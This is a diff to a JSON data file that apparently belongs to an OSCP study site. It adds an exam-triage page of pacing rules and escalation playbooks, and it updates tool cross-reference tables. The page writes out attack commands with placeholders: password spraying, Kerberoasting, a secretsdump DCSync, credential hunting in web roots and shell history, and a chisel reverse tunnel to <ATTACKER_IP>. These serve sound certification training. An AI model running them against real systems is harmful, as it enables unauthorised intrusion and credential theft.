@@ -1394,6 +1394,476 @@
    "commandCount": 9
   },
   {
+   "slug": "exam-triage",
+   "title": "Exam Triage — Clock, Score Route & Stuck Playbooks",
+   "navTitle": "",
+   "icon": "🧠",
+   "sector": "start",
+   "group": "start",
+   "groupLabel": "Start & Method",
+   "kind": "workflow",
+   "order": 35,
+   "reviewed": "2026-12-07",
+   "tags": [
+    "exam"
+   ],
+   "description": "the exam is won by route planning and time discipline, not by knowing one more exploit. Decide which boxes you are going to own before you scan, put a hard clock on every rabbit hole, and when a machine stalls, run a fixed cascade instead of re-running the same command. This page is the decision layer above the technique pages: the score arithmetic, the 45-minute rule, the zero-miss scan, and one stuck playbook each for foothold, Linux, Windows, AD and pivoting.",
+   "intro": [],
+   "sections": [
+    {
+     "id": "exam-triage-plan-the-route",
+     "title": "Plan the route",
+     "rawTitle": "Plan the route",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "exam-triage-01",
+       "n": "01",
+       "title": "Do the score arithmetic before the first scan",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "text",
+         "code": "Three standalones   20 each (10 user + 10 root/SYSTEM) = 60\nActive Directory    40 for the set\nPassing mark        70 (confirm against the current official guide)\n\nRoute A   2 standalones (40) + AD set (40) = 80\nRoute B   3 standalones (60) + partial AD (10+) = 70+"
+        },
+        {
+         "lang": "bash",
+         "code": "cat > <OUTPUT_FILE> <<'EOF'\nRoute:      A — two standalones + the AD set\nTarget 1:   10.10.10.11   drop if no foothold by 03:00\nTarget 2:   10.10.10.12\nAD start:   after 40 standalone points, or at the 8-hour mark\nHard stops: no single box past 90 minutes without a new lead\nEOF\ncat <OUTPUT_FILE>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a written route with named targets and the order you will attack them, plus the box you are willing to drop. The pass mark is high enough that a balanced route beats one perfect box.",
+        "decision": "the score adds to 70 or more with a route you can actually finish → start. It does not → add the third standalone to the plan, or move the AD set earlier.",
+        "next": "Step 02 before the first scan.",
+        "mistake": "attacking in the order the control panel lists the machines. Attack in the order that maximises points per hour, and leave the hardest box for last.",
+        "evidence": "the route file with a timestamp — it is the first note in the report's timeline."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "exam",
+       "tags": [
+        "exam"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "exam-triage-02",
+       "n": "02",
+       "title": "Put a hard clock on every box",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "date +%H:%M\necho \"<TARGET_IP> start $(date +%H:%M) cutoff $(date -d '+45 min' +%H:%M)\" >> ~/exam/clock.txt\ncat ~/exam/clock.txt"
+        },
+        {
+         "lang": "text",
+         "code": "Minute  0-10   port sweep and service versions\nMinute 10-25   deepest probe of the most promising port\nMinute 25-40   secondary ports and a second wordlist\nMinute 40-45   synthesis: is there a new lead?\nMinute 45      no new lead -> document, revert, switch box"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the cutoff time written down next to the target, and a new fact — a credential, a path, a version match — in the last 15 minutes.",
+        "decision": "a new lead appeared → extend by one 15-minute block and reset the clock. No lead at the cutoff → revert the host, record the dead ends, and switch. Never exceed 90 minutes on one machine.",
+        "next": "Step 03 on the next machine, or the matching stuck playbook (Steps 04-08) if you stay.",
+        "mistake": "\"I am almost there\" at minute 50. Sunk cost is the most expensive thing in the exam; the other boxes are still worth points.",
+        "evidence": "the clock file, the revert log, and one line on what you tried — it explains the time in the report."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "exam",
+       "tags": [
+        "exam"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "exam-triage-work-the-box",
+     "title": "Work the box",
+     "rawTitle": "Work the box",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "exam-triage-03",
+       "n": "03",
+       "title": "Run the two-stage zero-miss scan",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ports=$(nmap -p- --min-rate 1000 -T4 -Pn <TARGET_IP> | grep -E '^[0-9]+/' | cut -d/ -f1 | tr '\\n' ',' | sed 's/,$//')\necho \"$ports\"\nnmap -sC -sV -p\"$ports\" -Pn <TARGET_IP> -oN <OUTPUT_FILE>\nsudo nmap -sU --top-ports 20 -Pn <TARGET_IP> -oN udp-scan.txt &"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "every open TCP port, a version and default scripts on each, and the occasional UDP-only service (SNMP, DNS, TFTP). The staged scan finishes in about two minutes; `-A -p-` in one shot takes far longer and can drop packets.",
+        "decision": "versions on every port → start with the highest-value service (web, SMB, then the rest). A high port the first sweep missed → re-scan before you declare the box empty.",
+        "next": "Step 04 if the likely service yields nothing.",
+        "mistake": "scanning only the top 1,000 ports, or running `-A -p-` as the first command and burning the first 20 minutes. A high exam port is a deliberate test.",
+        "evidence": "both scan files, saved by host, with the command line at the top."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "exam",
+       "tags": [
+        "exam"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "exam-triage-04",
+       "n": "04",
+       "title": "Foothold stuck: re-scan, re-bust, default creds, searchsploit",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "nmap -p- --min-rate 5000 -Pn <TARGET_IP>\ncurl -s \"http://<TARGET_IP>/robots.txt\"\nffuf -u \"http://<TARGET_IP>/FUZZ\" -w <WORDLIST> -mc all -fc 404\nsearchsploit <PRODUCT> <VERSION>"
+        },
+        {
+         "lang": "bash",
+         "code": "# default credentials before brute force, on every login you have seen\nhydra -l admin -p admin <TARGET_IP> http-get /\nnxc smb <TARGET_IP> -u 'administrator' -p '<PASSWORD>' --shares"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a port the first sweep missed, a path the first wordlist missed (`/backup`, `/old`, `/test`, `/dev`), a version with a public exploit, or a login that accepts a default pair.",
+        "decision": "any of those appears → pursue it with the matching service page. Nothing after a full re-sweep and a second wordlist → the box is a privesc or credential-reuse problem; get a shell by another route or drop it at the cutoff.",
+        "next": "Step 03 to re-scan another host, or the relevant service page once you have a vector.",
+        "mistake": "brute-forcing a login before trying three default pairs and reading the page source for comments and endpoints.",
+        "evidence": "the second scan, the second wordlist, and the exploit or credential that worked."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "exam",
+       "tags": [
+        "exam"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "exam-triage-unstick-the-escalation",
+     "title": "Unstick the escalation",
+     "rawTitle": "Unstick the escalation",
+     "blocks": [
+      {
+       "type": "step",
+       "id": "exam-triage-05",
+       "n": "05",
+       "title": "Linux privesc stuck: the five-check cascade",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "sudo -l\nfind / -perm -4000 -type f 2>/dev/null\ngetcap -r / 2>/dev/null\ncat /etc/crontab\ngrep -r \"password\" /var/www/ 2>/dev/null\ncat ~/.bash_history"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a `NOPASSWD` entry you can drive with GTFOBins, an unusual SUID binary, a capability such as `cap_setuid`, a root cron job with a writable target, or a password in a config or history file.",
+        "decision": "any hit → exploit it with the Linux privesc page. All five clean → run LinPEAS once and chase only red/yellow findings; do not run a kernel exploit until the exact version matches.",
+        "next": "the Linux privesc page for the specific check, then Step 08 if the box is owned.",
+        "mistake": "starting with LinPEAS. It prints hundreds of lines and buries the one finding the five manual checks would have shown in two minutes.",
+        "evidence": "the command that proved the escalation, plus the proof file read from its original path."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "exam",
+       "tags": [
+        "exam"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "exam-triage-06",
+       "n": "06",
+       "title": "Windows privesc stuck: privileges, creds, services, RunAs",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "target",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "powershell",
+         "code": "whoami /priv\nsysteminfo\ncmdkey /list\nwmic service get name,displayname,pathname,startmode\nreg query HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer\nGet-History"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "`SeImpersonate` or `SeAssignPrimaryToken` (Potato family), an unquoted service path or weak service permissions, `AlwaysInstallElevated` set twice, stored credentials for `runas`, or a missing patch that matches the build.",
+        "decision": "a privilege is abusable → Potato or the matching technique. Stored credentials → `runas /user:` once. Nothing → WinPEAS once, then a version-matched kernel exploit only as a last resort.",
+        "next": "the Windows privesc page for the specific vector, then Step 08.",
+        "mistake": "ignoring `cmdkey /list` and PowerShell history. Reused admin credentials resolve more exam boxes than kernel exploits.",
+        "evidence": "the privilege or credential used, the command, and the proof file as Administrator/SYSTEM."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "exam",
+       "tags": [
+        "exam"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "exam-triage-07",
+       "n": "07",
+       "title": "AD stuck: users, one spray, roast, graph, then DCSync",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "kali",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "kerbrute userenum --dc <DOMAIN_CONTROLLER_IP> -d <DOMAIN> <USERLIST>\nrpcclient -U \"\" <DOMAIN_CONTROLLER_IP> -c enumdomusers\nnxc smb <DOMAIN_CONTROLLER_IP> -u <USERLIST> -p '<PASSWORD>' --continue-on-success\nimpacket-GetNPUsers <DOMAIN>/ -dc-ip <DOMAIN_CONTROLLER_IP> -usersfile <USERLIST> -no-pass\nimpacket-GetUserSPNs <DOMAIN>/<USERNAME>:<PASSWORD> -dc-ip <DOMAIN_CONTROLLER_IP> -request\nbloodhound-python -u <USERNAME> -p '<PASSWORD>' -d <DOMAIN> -ns <DOMAIN_CONTROLLER_IP> -c all\nimpacket-secretsdump <DOMAIN>/<USERNAME>:<PASSWORD>@<DOMAIN_CONTROLLER_IP>"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "a valid username list, one password that works somewhere, an AS-REP or Kerberoast hash that cracks, a BloodHound edge you can actually use, or — once you are Domain Admin — the DCSync dump.",
+        "decision": "a roastable account → crack offline and reuse. Graph shows a short ACL path → follow it. Nothing → re-enumerate every host with the credentials you already have; AD is a credential snowball, not a brute-force target.",
+        "next": "the AD pages for the specific edge, then Step 08.",
+        "mistake": "spraying a large password list. One seasonal password across all users avoids lockout; a wide spray locks the domain and loses the set.",
+        "evidence": "the username source, the hash and its crack, the graph path, and the DCSync output (redacted per the engagement rules)."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "exam",
+       "tags": [
+        "exam"
+       ]
+      },
+      {
+       "type": "step",
+       "id": "exam-triage-08",
+       "n": "08",
+       "title": "Pivot stuck, then the abandonment rule",
+       "priority": "Core",
+       "priorityRaw": "Core",
+       "runOn": "either",
+       "status": "Documented",
+       "statusRaw": "Documented",
+       "commands": [
+        {
+         "lang": "bash",
+         "code": "ping -c2 <ATTACKER_IP>\nwhich ssh socat chisel\nssh -D <SOCKS_PORT> -N <USERNAME>@<TARGET_IP>\nproxychains nmap -sT -p 80,445,3389 <INTERNAL_SUBNET>"
+        },
+        {
+         "lang": "bash",
+         "code": "# when SOCKS is too slow for a full sweep\nchisel server -p <LOCAL_PORT> --reverse\n# on the target\n./chisel client <ATTACKER_IP>:<LOCAL_PORT> R:socks"
+        }
+       ],
+       "outputs": [],
+       "fields": {
+        "lookFor": "the compromised host reaching Kali, an SSH client or chisel binary on it, and a proxychained scan that returns answers from the internal subnet.",
+        "decision": "the tunnel answers → scan the hidden subnet and return to Step 04 for each new host. No egress of any kind → try a different pivot host or protocol; if 45 minutes pass with no route, drop the chain and bank the flags you already have.",
+        "next": "Step 03 on the first internal host answers, or the report if the chain is abandoned.",
+        "mistake": "pivoting before you own the host properly. A shell you cannot re-obtain is not a pivot; stabilise and record the path first.",
+        "evidence": "the egress test, the tunnel command, the scanning output, and the reason the chain was abandoned if it was."
+       },
+       "nextStep": "",
+       "notes": "",
+       "tables": [],
+       "service": "exam",
+       "tags": [
+        "exam"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "exam-triage-decision-tree",
+     "title": "Decision tree",
+     "rawTitle": "Decision tree",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Finding",
+        "Do this",
+        "Do not"
+       ],
+       "rows": [
+        [
+         "No route written down",
+         "Score the exam first (Step 01)",
+         "Start scanning the first IP"
+        ],
+        [
+         "45 minutes, no new lead",
+         "Revert and switch (Step 02)",
+         "\"One more try\""
+        ],
+        [
+         "Port sweep looks thin",
+         "Re-scan all TCP + UDP (Step 03)",
+         "Assume the box is empty"
+        ],
+        [
+         "Version on a port",
+         "`searchsploit` in 30 seconds (Step 04)",
+         "Read the whole exploit first"
+        ],
+        [
+         "Shell but no root",
+         "Five-check cascade (Step 05/06)",
+         "Run LinPEAS/WinPEAS first"
+        ],
+        [
+         "AD user but no path",
+         "Roast + BloodHound (Step 07)",
+         "Spray a large wordlist"
+        ],
+        [
+         "One host, no route deeper",
+         "Try a second pivot, then drop (Step 08)",
+         "Rebuild the same tunnel five times"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "exam-triage-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "Re-running the same command",
+         "Rabbit hole",
+         "Apply Step 02 and switch boxes"
+        ],
+        [
+         "\"Almost there\" past the cutoff",
+         "Sunk cost",
+         "Revert and bank other points"
+        ],
+        [
+         "Accounts lock during a spray",
+         "Too many attempts",
+         "One password, check the lockout policy first"
+        ],
+        [
+         "Proxychained scans hang",
+         "Connect scan through SOCKS is slow",
+         "`-sT`, small port list, then chisel"
+        ],
+        [
+         "Flags captured but not submitted",
+         "Deferred admin",
+         "Paste into the control panel immediately"
+        ],
+        [
+         "Report needs a command you did not save",
+         "Notes skipped",
+         "Recover from shell history and document the gap"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "exam-triage-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The route plan and the clock log, with timestamps.",
+        "Both scan files per host, and the UDP scan.",
+        "The revert log and a one-line record of every dead end.",
+        "The credential or exploit that unstuck each stage.",
+        "Every flag captured in the control panel, with the screenshot filename in the notes."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "exam-triage-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`nmap -h`, `ffuf -h`, `searchsploit -h`, `ssh -h`, `chisel --help`.",
+        "OffSec exam guide:",
+        "OffSec FAQ (scoring and tool rules):",
+        "GTFOBins:",
+        "BloodHound:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "exam-triage-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "Commands were adapted from the private lotus-vault exam battlecards and standalone-engine notes, then checked against the locally installed `nmap`, `ffuf`, `searchsploit`, `ssh`, `proxychains`, `nxc`, `impacket-*` and `bloodhound-python` help output where the tool exists. The `chisel` client, `kerbrute`, `LinPEAS`, `WinPEAS`, `cmdkey` and `runas` are not installed here and are named as standard tools from source."
+      },
+      {
+       "type": "p",
+       "text": "No exam was taken for this page, so every step is **Documented**. Scoring, the pass mark, tool restrictions and timings are set by OffSec and have changed before — confirm them against the current official guide before exam day. The 45-minute and 90-minute limits are a working rule for pacing, not an official requirement."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 8,
+   "commandCount": 12
+  },
+  {
    "id": "4011e51238b58192a726f4738738085a",
    "slug": "exam-checklist",
    "title": "OSCP Exam Checklist & Evidence Collection",
@@ -37776,7 +38246,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "420"
+         "428"
         ]
        ]
       },
@@ -37918,7 +38388,7 @@
          "Kali / Linux",
          "user; root for -sS, -sU, -O and most NSE scripts",
          "Checked on 7.99. --script names must exist in /usr/share/nmap/scripts.",
-         "Troubleshooting, Nmap, Vulnerability Assessment, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, TFTP, POP3 & IMAP, Oracle TNS, Rsync, r-services, VNC & X11, HTTP & HTTPS, Common Web Applications, Payloads & Web Shells, Active Directory, Tunneling & Pivoting"
+         "Exam Triage, Troubleshooting, Nmap, Vulnerability Assessment, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, TFTP, POP3 & IMAP, Oracle TNS, Rsync, r-services, VNC & X11, HTTP & HTTPS, Common Web Applications, Payloads & Web Shells, Active Directory, Tunneling & Pivoting"
         ],
         [
          "**Node.js**",
@@ -38110,7 +38580,7 @@
          "Kali / Linux",
          "user; root for psexec, smbserver and ntlmrelayx (ports 445/80)",
          "Kali and Debian install impacket-<module> wrappers; a source checkout or upstream pip install gives <module>.py. The arguments are identical.",
-         "NFS, Databases, RDP, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, AD Trusts, Windows Privilege Escalation"
+         "Exam Triage, NFS, Databases, RDP, Shells & File Transfer, File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, AD Trusts, Windows Privilege Escalation"
         ],
         [
          "**NetExec**",
@@ -38119,7 +38589,7 @@
          "Kali / Linux",
          "user; admin on the target for Pwn3d!",
          "Checked on 1.5.1. CrackMapExec (cme) is deprecated but still installs and takes the same arguments; prefer nxc.",
-         "SMB, NFS, SNMP, WinRM, POP3 & IMAP, Login Brute Forcing, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, AD Trusts, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting, Credential Hunting"
+         "Exam Triage, SMB, NFS, SNMP, WinRM, POP3 & IMAP, Login Brute Forcing, Shells & File Transfer, Active Directory, BloodHound, Bleeding Edge Vulnerabilities, Post-Exploitation & Lateral Movement, Pass the Ticket & Pass the Certificate, AD Trusts, Windows Privilege Escalation, Passwords & Hashes, Tunneling & Pivoting, Credential Hunting"
         ],
         [
          "**rpcclient**",
@@ -38128,7 +38598,7 @@
          "Kali / Linux",
          "user",
          "Legacy MS-RPC commands; many need credentials, a null session rarely answers them now.",
-         "SMB"
+         "Exam Triage, SMB"
         ],
         [
          "**smbclient**",
@@ -38194,7 +38664,7 @@
          "Kali / Linux",
          "user with a valid domain credential",
          "Needs DNS resolution of the domain and TCP to the DC. Writes a zip the BloodHound UI ingests.",
-         "Active Directory, BloodHound, Windows Privilege Escalation"
+         "Exam Triage, Active Directory, BloodHound, Windows Privilege Escalation"
         ],
         [
          "**bloodyAD**",
@@ -38221,7 +38691,7 @@
          "Kali / Linux",
          "user",
          "Go binary, not a distro package on every build. User enumeration is loud in the DC logs.",
-         "Active Directory"
+         "Exam Triage, Active Directory"
         ],
         [
          "**ldapsearch**",
@@ -38323,7 +38793,7 @@
          "Kali / Linux",
          "user",
          "No default timeout: add --max-time on anything that can hang. -I is HEAD and behaves differently from a GET.",
-         "Troubleshooting, Directory & Virtual Host Enumeration, OSINT & External Footprinting, Vulnerability Assessment, FTP, DNS, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Login Brute Forcing, Web Proxies, Shells & File Transfer, File Transfer, Tunneling & Pivoting, Credential Hunting"
+         "Exam Triage, Troubleshooting, Directory & Virtual Host Enumeration, OSINT & External Footprinting, Vulnerability Assessment, FTP, DNS, WinRM, Debug Ports, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, SQL Injection, Cross-Site Scripting, File Inclusion, Command Injection, File Upload, IDOR, XXE, Common Web Applications, Security Filters & HTTP Verb Tampering, Login Brute Forcing, Web Proxies, Shells & File Transfer, File Transfer, Tunneling & Pivoting, Credential Hunting"
         ],
         [
          "**feroxbuster**",
@@ -38341,7 +38811,7 @@
          "Kali / Linux",
          "user",
          "Checked on 2.1.0-dev. -s hides connection errors and exits 0 with no hits, so do not use it blind.",
-         "Directory & Virtual Host Enumeration, HTTP & HTTPS, File Upload, IDOR, Web Proxies"
+         "Exam Triage, Directory & Virtual Host Enumeration, HTTP & HTTPS, File Upload, IDOR, Web Proxies"
         ],
         [
          "**Gobuster**",
@@ -38506,7 +38976,7 @@
          "Kali / Linux",
          "user",
          "Rate limits and account lockout are real; check the password policy before spraying.",
-         "Databases, RDP, POP3 & IMAP, VNC & X11, Login Brute Forcing, Passwords & Hashes"
+         "Exam Triage, Databases, RDP, POP3 & IMAP, VNC & X11, Login Brute Forcing, Passwords & Hashes"
         ],
         [
          "**Inveigh**",
@@ -38608,7 +39078,7 @@
          "Kali / Linux",
          "user",
          "The client must match the server version; run the binary for both sides.",
-         "Tunneling & Pivoting"
+         "Exam Triage, Tunneling & Pivoting"
         ],
         [
          "**Evil-WinRM**",
@@ -38761,7 +39231,7 @@
          "Kali / Linux",
          "user",
          "-o PreferredAuthentications=none is the fast way to list allowed methods.",
-         "SSH, NFS, POP3 & IMAP, Rsync, Tunneling & Pivoting, Cracking Protected Files & Archives"
+         "Exam Triage, SSH, NFS, POP3 & IMAP, Rsync, Tunneling & Pivoting, Cracking Protected Files & Archives"
         ],
         [
          "**Plink**",
@@ -38779,7 +39249,7 @@
          "Kali / Linux",
          "user",
          "TCP only. Check /etc/proxychains4.conf (not proxychains.conf on Kali) for the socks line.",
-         "Troubleshooting, Nmap, Tunneling & Pivoting"
+         "Exam Triage, Troubleshooting, Nmap, Tunneling & Pivoting"
         ],
         [
          "**Python 3**",
@@ -38833,7 +39303,7 @@
          "Kali / Linux",
          "user",
          "Local copy of Exploit-DB; searchsploit -u updates it. Paths in old exploits are usually wrong for your target.",
-         "FTP, SMTP, Common Web Applications, Exploit Research & Payload Handling, Metasploit Framework, Linux Privilege Escalation, Windows Privilege Escalation"
+         "Exam Triage, FTP, SMTP, Common Web Applications, Exploit Research & Payload Handling, Metasploit Framework, Linux Privilege Escalation, Windows Privilege Escalation"
         ],
         [
          "**socat**",
@@ -38944,7 +39414,7 @@
          "Windows",
          "user",
          "Stores credentials in the user profile; /list shows them, /delete:target removes them.",
-         "Windows Privilege Escalation, Credential Hunting"
+         "Exam Triage, Windows Privilege Escalation, Credential Hunting"
         ],
         [
          "**EoPLoadDriver**",
@@ -39106,7 +39576,7 @@
          "Windows",
          "user; admin for HKLM writes",
          "Use reg query/save/export; PowerShell's HKLM:\\ paths are a different syntax and do not mix with reg.exe arguments.",
-         "RDP, Windows Privilege Escalation"
+         "Exam Triage, RDP, Windows Privilege Escalation"
         ],
         [
          "**Rubeus**",
@@ -39205,7 +39675,7 @@
          "Windows",
          "user; admin for process create",
          "Deprecated and absent on recent builds; PowerShell CIM cmdlets replace it.",
-         "Windows Privilege Escalation"
+         "Exam Triage, Windows Privilege Escalation"
         ]
        ]
       }
@@ -39491,9 +39961,9 @@
    "icon": "🧭",
    "order": 10,
    "description": "How to work a box and how to work the exam: the process, the clock, the notes and the evidence you keep.",
-   "pageCount": 6,
-   "stepCount": 23,
-   "commandCount": 18
+   "pageCount": 7,
+   "stepCount": 31,
+   "commandCount": 30
   },
   {
    "id": "recon",
